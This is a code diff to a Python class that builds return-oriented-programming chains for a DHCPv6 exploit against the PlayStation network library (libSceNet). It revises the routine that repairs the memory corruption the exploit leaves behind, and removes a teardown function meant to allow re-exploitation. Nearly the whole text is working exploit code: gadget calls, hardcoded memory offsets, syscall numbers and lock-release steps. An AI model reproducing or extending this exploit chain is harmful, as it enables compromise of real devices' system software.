@@ -272,17 +272,23 @@ class Rop:
         """Full repair of libSceNet data section after DHCPv6 exploit.
 
         Fixes all corruption from the exploit's exchanges:
-          - timer_mgr_head (N+0x65230): zeroed (dangling timer chain)
-          - data_start (N+0x49160): restored to N+0x49170
-          - session_list_head (N+0x65218,0x65220): zeroed (dangling fake session)
-          - BSS unlink artifacts (N+0x50008,0x50010): zeroed (FreeChunk
-            unlink writes fd/bk to these benign BSS addresses)"""
+          - timer_mgr_head (N+0x65230): zeroed (stops dangling timer walk)
+          - timer free_head/tail: zeroed
+          - session_list_head (N+0x65218,0x65220): zeroed
+          - BSS unlink artifacts (N+0x50008,0x50010): zeroed
+          - DHCPv6 globals (fds, thread, state): zeroed
+          - data_start (N+0x49160): restored to N+buf_recv
+          - sceNetSync(3): mutex unlocked, condvar signaled
+
+        DHCPv6 fd values are zeroed but not close()'d — this is called by
+        every phase0() so close must not be here (second call would close
+        fd 0). The 3 leaked fds are harmless."""
         N = self.N
         LOAD = self.LC + LC_LOAD_RDI
         tmr = N_OFF_TMR6
         sh = N_SESSION_HEAD
 
-        # Zero: timer_mgr, session_list, BSS artifacts, ALL DHCPv6 globals
+        # Zero timer_mgr and session_list first to stop dangling walks
         self.pop_rax(0)
         self.pop_rdi(N + N_OFF_TMR6_HEAD);  self.store()
         self.pop_rdi(N + tmr + 0x10);       self.store()  # timer free_head
@@ -389,57 +395,14 @@ class Rop:
         return dummy_off, frame_off
 
     def exit_thread(self):
-        """Cleanly terminate the current thread via thr_exit(NULL).
-        WARNING: crashes if the thread holds a lock — use exit_thread_clean()
-        for the DHCPv6 timer thread which holds sceNetSync(3)."""
+        """Terminate the current thread via thr_exit(NULL).
+        Call repair_net_state() first to release sceNetSync(3)."""
         SYS_THR_EXIT = 431
         if (self.pos() // 8) % 2 == 0:
             self.nop()
         self.pop_rax(SYS_THR_EXIT)
         self.pop_rdi(0)
         self.qw(self.LK_base + LK['clean_syscall'])
-        self._has_ending = True
-
-    def exit_thread_clean(self):
-        """Full DHCPv6 teardown + thread exit, enabling re-exploitation.
-
-        Replicates sceNetAddrConfig6Stop's cleanup path:
-          1. Close DHCPv6 socket (N+0x65248), RA socket (N+0x6524c), epoll (N+0x65250)
-          2. Zero all DHCPv6 globals (0x65248-0x65268)
-          3. SignalDhcp6EventLoop() — releases sceNetSync(3)
-          4. sceNetThreadExit() — calls scePthreadExit(0)
-
-        After this, sceNetAddrConfig6Start can reinitialize from scratch.
-        NOTE: "Test Internet Connection" may crash on reinit since the DHCPv6
-        subsystem state is only partially reconstructable. This is preferable
-        to halt(), whose usleep(0x7FFFFFFF) expires after ~36 minutes and
-        crashes SceShellCore when the pivot reads stale memory."""
-        LOAD = self.LC + LC_LOAD_RDI       # mov rax,[rdi]; ret
-        sh = N_SESSION_HEAD
-
-        # Close 3 fds: load fd from global, store into close's RDI, call close
-        for fd_delta in [0x30, 0x34, 0x38]:
-            self.pop_rdi(self.N + sh + fd_delta)
-            self.qw(LOAD)                   # RAX = fd value
-            fd_slot = self.pos() + 8
-            self.pop_rdi(0)
-            self.store()                    # [fd_slot] = fd
-            self.align()
-            self.set(fd_slot, self.addr(self.pos() + 8))
-            self.pop_rdi(0)                 # patched with fd
-            self.call_lk('close')
-
-        # Zero DHCPv6 globals (5 qwords from session_head+0x30)
-        self.pop_rax(0)
-        for delta in [0x30, 0x38, 0x40, 0x48, 0x50]:
-            self.pop_rdi(self.N + sh + delta)
-            self.store()
-
-        # Release sync lock + exit thread
-        self.align()
-        self.call_n(_sn['signal_eventloop'])
-        self.align()
-        self.call_n(_sn['thread_exit'])
         self._has_ending = True
 
     def tcp_send(self, length):
@@ -602,7 +565,7 @@ class Rop:
 
     def build(self, auto_ending=True):
         if auto_ending and not self._has_ending:
-            self.exit_thread_clean()
+            self.exit_thread()
         for s, t in self._links:
             struct.pack_into('<Q', self.buf, s, self.addr(t))
         self.validate()
